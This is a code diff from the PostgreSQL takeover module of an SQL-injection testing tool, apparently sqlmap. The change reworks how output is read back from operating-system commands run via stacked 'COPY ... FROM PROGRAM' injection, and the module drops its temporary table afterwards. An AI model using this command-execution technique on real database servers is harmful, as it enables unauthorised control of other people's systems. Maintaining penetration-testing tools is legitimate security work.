@@ -16,6 +16,7 @@ from lib.core.common import isListLike
 from lib.core.common import isNoneValue
 from lib.core.common import isStackingAvailable
 from lib.core.common import randomStr
+from lib.core.common import unArrayizeValue
 from lib.core.compat import LooseVersion
 from lib.core.convert import getText
 from lib.core.data import conf
@@ -110,15 +111,12 @@ class Takeover(GenericTakeover):
             self._forgedCmd += "COPY %s FROM PROGRAM '%s' WITH (FORMAT csv, DELIMITER E'\\x01', QUOTE E'\\x02', NULL E'\\x03');" % (self.cmdTblName, cmd.replace("'", "''"))
             inject.goStacked(self._forgedCmd)
 
-            query = "SELECT %s FROM %s" % (self.tblField, self.cmdTblName)
-            output = inject.getValue(query, resumeValue=False)
+            # NOTE: aggregated as blind techniques can't retrieve multiple rows
+            query = "SELECT COALESCE(STRING_AGG(%s,CHR(10)),' ') FROM %s" % (self.tblField, self.cmdTblName)
+            output = unArrayizeValue(inject.getValue(query, resumeValue=False, safeCharEncode=False))
 
-            if isListLike(output):
-                output = flattenValue(output)
-                output = filterNone(output)
-
-                if not isNoneValue(output):
-                    output = os.linesep.join(output)
+            if not (output or "").strip():
+                output = None
 
             self._cleanupCmd = "DROP TABLE %s" % self.cmdTblName
             inject.goStacked(self._cleanupCmd)
